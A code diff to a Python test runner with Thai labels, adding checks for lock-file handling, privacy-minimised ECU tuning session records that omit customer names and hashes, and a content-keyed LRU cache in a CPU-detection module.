+        pid_mismatch_preserved = os.path.exists(owned_lock_path)
+        if pid_mismatch_preserved:
+            os.remove(owned_lock_path)
+    report.check("PID ใน lock ไม่ตรงกับโปรเซสนี้ → ห้ามลบ", pid_mismatch_preserved)
     report.check("ปลด lock แล้วจองใหม่ได้", storage.acquire_lock() is True)
     storage.release_lock()
 
@@ -669,21 +1727,26 @@ def _run_suites(db: dict, report: Report, temp_dir: str) -> None:
         report.check("ECU ที่ไม่รู้จัก → คืน None (ไม่เดา)",
                      ecutune.lookup_ecu("99999-XXX-XXX") is None)
 
-        # --- บันทึกงานจูน ---
-        rec = ecutune.session_record("PCX150 ลูกค้าA", stock, tuned_path, "เพิ่มน้ำมันกลาง")
-        report.check("สร้างบันทึกงานจูนได้", rec["summary"]["diff_bytes"] == 64)
+        # --- เก็บเฉพาะสรุปผลต่าง ไม่เก็บ firmware/customer-specific details ---
+        rec = ecutune.session_record(stock, tuned_path)
+        report.check("สร้างสรุปผลต่างทางเทคนิคได้", rec["summary"]["diff_bytes"] == 64)
         saved = ecutune.save_session(rec, ecu_dir)
-        report.check("บันทึกงานจูนลงไฟล์ได้", os.path.getsize(saved) > 50)
+        report.check("บันทึกสรุปทางเทคนิคลงไฟล์ในเครื่องได้", os.path.getsize(saved) > 50)
         sessions = ecutune.load_sessions(ecu_dir)
-        report.check("อ่านประวัติงานจูนกลับมาได้", len(sessions) == 1)
-        report.check("ประวัติเก็บชื่องาน/หมายเหตุครบ",
-                     sessions[0]["job"] == "PCX150 ลูกค้าA"
-                     and "กลาง" in sessions[0]["notes"])
+        report.check("อ่านประวัติสรุปทางเทคนิคกลับมาได้", len(sessions) == 1)
+        stored = repr(sessions[0])
+        private_fields = ("old", "new", "diff", "file", "name", "md5", "sha256",
+                          "ecu_ids", "first_16", "job", "notes")
+        report.check("ประวัติไม่เก็บ firmware, ECU ID, hash, ชื่อ หรือ path",
+                     all(f"'{key}'" not in stored for key in private_fields)
+                     and str(stock) not in stored and str(tuned_path) not in stored
+                     and os.path.basename(stock) not in stored
+                     and os.path.basename(tuned_path) not in stored)
 
-        # --- ช่วยแยก path ที่ชื่องานมีเว้นวรรค ---
+        # --- คำสั่งจดรับเฉพาะ path 2 ไฟล์ ไม่รับ label/หมายเหตุ ---
         import main as main_mod
-        parts = ["PCX150", "ลูกค้าA", stock, tuned_path, "เพิ่มน้ำมัน"]
-        report.check("หา path คู่แรกที่ไฟล์มีจริงได้", main_mod._find_path_pair(parts) == 2)
+        parts = [stock, tuned_path]
+        report.check("ระบุคู่ path ได้โดยไม่มีชื่องานลูกค้า", main_mod._find_path_pair(parts) == 0)
     finally:
         import shutil as _sh
 
@@ -895,6 +1958,32 @@ def _run_suites(db: dict, report: Report, temp_dir: str) -> None:
         report.check("ความถี่ไบต์ normalize เป็น ~1.0",
                      abs(sum(freq_mixed.values()) - 1.0) < 0.01)
 
+        # Cache ต้องผูกกับเนื้อหา ไม่ใช่ id/ความยาวซึ่ง Python นำกลับมาใช้ได้
+        cpuidmod._analysis_cache.clear()
+        cache_a = bytes([0, 1]) * 2048
+        freq_a = cpuidmod.analyse(cache_a)[1]
+        cache_b = bytes([2, 3]) * 2048
+        freq_b = cpuidmod.analyse(cache_b)[1]
+        report.check("CPU analysis cache ใช้ bytes เป็น key",
+                     bool(cpuidmod._analysis_cache)
+                     and all(isinstance(key, bytes) for key in cpuidmod._analysis_cache))
+        report.check("ไฟล์ขนาดเท่ากันแต่เนื้อหาต่างกันได้ความถี่แยกกัน",
+                     freq_a.get(0, 0) > 0.4 and freq_a.get(2, 0) < 0.01
+                     and freq_b.get(2, 0) > 0.4 and freq_b.get(0, 0) < 0.01)
+
+        cpuidmod._analysis_cache.clear()
+        cache_limit = cpuidmod._ANALYSIS_CACHE_LIMIT
+        cache_entries = [bytes([i]) * 2048 for i in range(cache_limit + 1)]
+        for entry in cache_entries[:cache_limit]:
+            cpuidmod.analyse(entry)
+        cpuidmod.analyse(cache_entries[0])  # hit ย้าย entry แรกไปเป็น MRU
+        cpuidmod.analyse(cache_entries[-1])
+        report.check("CPU analysis cache มีเพดานและขับ LRU ที่เก่าสุดออก",
+                     len(cpuidmod._analysis_cache) == cache_limit
+                     and cache_entries[0] in cpuidmod._analysis_cache
+                     and cache_entries[1] not in cpuidmod._analysis_cache
+                     and cache_entries[-1] in cpuidmod._analysis_cache)
+
         # --- ไฟล์ที่ต้องตอบ "ไม่ทราบ" ---
         r_blank = cpuidmod.detect("blank.bin", blank)
         report.check("flash ว่างทั้งไฟล์ → ตอบไม่ทราบ", not r_blank["ok"])
@@ -957,6 +2046,8 @@ def _run_suites(db: dict, report: Report, temp_dir: str) -> None:
 
         _sh.rmtree(cpu_dir, ignore_errors=True)
 
+    _run_finance_news_suite(db, report)
+    _run_osiris_suite(db, report, temp_dir)
 
 
 def run() -> int:
